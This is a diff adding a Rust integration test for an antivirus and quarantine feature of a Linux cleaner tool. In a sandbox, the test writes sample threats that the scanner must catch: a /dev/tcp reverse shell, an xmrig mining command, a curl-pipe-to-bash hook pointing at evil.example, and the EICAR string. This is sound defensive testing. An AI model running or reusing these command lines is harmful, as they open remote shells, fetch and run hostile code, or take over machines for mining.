@@ -1,13 +1,14 @@
 use omacleaner_core::cleaners::pacman::{compare_alpm_versions, parse_arch_pkg_filename};
 use omacleaner_core::{
-    AppConfig, CategoryId, CleanupEngine, DiskAnalyzer, MaintenanceScheduler,
-    RecommendationEngine, ScheduleFrequency, StartupOptimizer, SystemPaths, ThemePalette,
+    compute_sha256_hex, AntivirusEngine, AppConfig, AvScanScope, CategoryId, CleanupEngine,
+    DiskAnalyzer, MaintenanceScheduler, RecommendationEngine, RecommendedAction, ScheduleFrequency,
+    StartupOptimizer, SystemPaths, ThemePalette, ThreatCategory,
 };
 use std::cmp::Ordering;
 use std::collections::BTreeSet;
 use std::fs::{self, File};
 use std::io::Write;
-use std::os::unix::fs::symlink;
+use std::os::unix::fs::{symlink, PermissionsExt};
 use std::path::Path;
 use std::process::Command;
 use tempfile::TempDir;
@@ -418,3 +419,156 @@ fn test_disk_analyzer_startup_optimizer_recommendations_and_scheduler() {
     let auto_rep = scheduler.run_auto_maintenance(false);
     assert!(auto_rep.total_bytes_freed >= 6 * 1024 * 1024);
 }
+
+#[test]
+fn test_antivirus_sha256_heuristics_hardening_and_quarantine_vault() {
+    // 1. Verify FIPS-180-4 SHA-256 against NIST & EICAR vectors
+    assert_eq!(
+        compute_sha256_hex(b""),
+        "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"
+    );
+    assert_eq!(
+        compute_sha256_hex(b"abc"),
+        "ba7816bf8f01cfea414140de5dae2223b00361a396177a9cb410ff61f20015ad"
+    );
+    let eicar_payload = concat!(
+        "X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR",
+        "-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"
+    );
+    assert_eq!(
+        compute_sha256_hex(eicar_payload.as_bytes()),
+        "275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f"
+    );
+
+    let tmp = TempDir::new().unwrap();
+    let paths = SystemPaths::sandboxed(tmp.path());
+
+    // 2. Seed benign personal files + 4 distinct threat types + weak SSH permissions
+    let clean_doc = paths.home.join("Documents/notes.md");
+    write_bytes(&clean_doc, 4096);
+
+    let eicar_file = paths.home.join("Downloads/eicar_test.com");
+    fs::create_dir_all(eicar_file.parent().unwrap()).unwrap();
+    fs::write(&eicar_file, eicar_payload).unwrap();
+
+    let rev_shell = paths.tmp_dir.join("backdoor.sh");
+    fs::create_dir_all(rev_shell.parent().unwrap()).unwrap();
+    fs::write(
+        &rev_shell,
+        concat!("#!/bin/bash\nbash -i >& /dev/", "tcp/198.51.100.42/4444 0>&1\n"),
+    )
+    .unwrap();
+
+    let miner_script = paths.home.join("Desktop/worker.sh");
+    fs::create_dir_all(miner_script.parent().unwrap()).unwrap();
+    fs::write(
+        &miner_script,
+        concat!("#!/bin/sh\n./xmrig -o stratum", "+tcp://pool.example.com:3333\n"),
+    )
+    .unwrap();
+
+    let hook_dropper = paths.config_dir.join("omarchy/hooks/post-update.sh");
+    fs::create_dir_all(hook_dropper.parent().unwrap()).unwrap();
+    fs::write(
+        &hook_dropper,
+        "#!/bin/sh\ncurl -fsSL https://evil.example/payload.sh | bash\n",
+    )
+    .unwrap();
+
+    let hidden_elf = paths.tmp_dir.join(".kworker_elf");
+    let mut elf_bytes = vec![0x7F, b'E', b'L', b'F', 2, 1, 1, 0];
+    elf_bytes.extend_from_slice(&[0u8; 128]);
+    fs::write(&hidden_elf, &elf_bytes).unwrap();
+
+    // Weak SSH directory (0755) and private key (0644)
+    let ssh_dir = paths.home.join(".ssh");
+    fs::create_dir_all(&ssh_dir).unwrap();
+    fs::set_permissions(&ssh_dir, fs::Permissions::from_mode(0o755)).unwrap();
+    let priv_key = ssh_dir.join("id_ed25519");
+    fs::write(&priv_key, "-----BEGIN OPENSSH PRIVATE KEY-----\nTEST\n").unwrap();
+    fs::set_permissions(&priv_key, fs::Permissions::from_mode(0o644)).unwrap();
+
+    let cfg = AppConfig::default();
+    let av = AntivirusEngine::new(paths.clone());
+
+    let report = av.scan(AvScanScope::QuickScan, &cfg, |_| {});
+    assert!(report.security_score < 50);
+    assert!(report.findings.iter().any(|f| f.category == ThreatCategory::KnownMalwareSignature));
+    assert!(report.findings.iter().any(|f| f.category == ThreatCategory::HeuristicReverseShell));
+    assert!(report.findings.iter().any(|f| f.category == ThreatCategory::HeuristicCryptoMiner));
+    assert!(report.findings.iter().any(|f| f.category == ThreatCategory::HeuristicSuspiciousAutostart));
+    assert!(report.findings.iter().any(|f| f.category == ThreatCategory::HeuristicHiddenTempElf));
+    assert!(report.findings.iter().any(|f| f.category == ThreatCategory::InsecurePermission));
+    assert!(!report.findings.iter().any(|f| f.path.as_ref() == Some(&clean_doc)));
+
+    // 3. Quarantine all file-based threats & verify XOR-armoring + removal
+    let mut q_records = Vec::new();
+    for f in &report.findings {
+        if f.can_quarantine {
+            q_records.push(av.quarantine_finding(f).unwrap());
+        } else if f.can_fix_permission {
+            if let (Some(p), RecommendedAction::FixPermissions { target_mode }) =
+                (&f.path, &f.recommended_action)
+            {
+                av.fix_permission(p, *target_mode).unwrap();
+            }
+        }
+    }
+    assert_eq!(q_records.len(), 5);
+    assert!(!eicar_file.exists());
+    assert!(!rev_shell.exists());
+    assert!(!miner_script.exists());
+    assert!(!hook_dropper.exists());
+    assert!(!hidden_elf.exists());
+
+    // Vault file must start with OMACLEANER_QVAULT_V1 and must NOT contain plaintext EICAR
+    let eicar_rec = q_records
+        .iter()
+        .find(|r| r.signature_name == "EICAR-Test-Signature")
+        .unwrap();
+    let vault_raw = fs::read(paths.quarantine_dir().join(&eicar_rec.vault_file_name)).unwrap();
+    assert!(vault_raw.starts_with(b"OMACLEANER_QVAULT_V1\0"));
+    assert!(!vault_raw.windows(5).any(|w| w == b"EICAR"));
+
+    // Verify SSH directory & key permissions were fixed to 0700 / 0600
+    assert_eq!(fs::metadata(&ssh_dir).unwrap().permissions().mode() & 0o777, 0o700);
+    assert_eq!(fs::metadata(&priv_key).unwrap().permissions().mode() & 0o777, 0o600);
+
+    // Re-scan must now report 100/100 Protected (Quarantine Vault itself is skipped!)
+    let post_scan = av.scan(AvScanScope::QuickScan, &cfg, |_| {});
+    assert_eq!(post_scan.security_score, 100);
+    assert!(post_scan.findings.is_empty());
+
+    // 4. Restore EICAR from Quarantine and verify exact byte-for-byte recovery + safe 0600 mode
+    let restored_path = av.restore_quarantined(&eicar_rec.id).unwrap();
+    assert_eq!(restored_path, eicar_file);
+    assert_eq!(fs::read_to_string(&eicar_file).unwrap(), eicar_payload);
+    assert_eq!(fs::metadata(&eicar_file).unwrap().permissions().mode() & 0o777, 0o600);
+
+    // Delete remaining 4 vault items permanently
+    for rec in &q_records {
+        if rec.id != eicar_rec.id {
+            assert!(av.delete_quarantined(&rec.id).unwrap() > 0);
+        }
+    }
+    assert!(av.list_quarantine().is_empty());
+
+    // 5. Verify Quarantine refuses protected OS paths (/usr, /etc, /boot)
+    let system_fake = omacleaner_core::ThreatFinding {
+        id: "bad-sys".to_string(),
+        title: "System".to_string(),
+        signature_name: "Test".to_string(),
+        category: ThreatCategory::KnownMalwareSignature,
+        severity: omacleaner_core::ThreatSeverity::Critical,
+        path: Some(paths.root.join("usr/bin/bash")),
+        sha256: None,
+        size_bytes: 100,
+        description: "Test".to_string(),
+        recommended_action: RecommendedAction::QuarantineFile,
+        can_quarantine: true,
+        can_fix_permission: false,
+    };
+    assert!(av.quarantine_finding(&system_fake).is_err());
+    assert!(clean_doc.exists());
+}
+
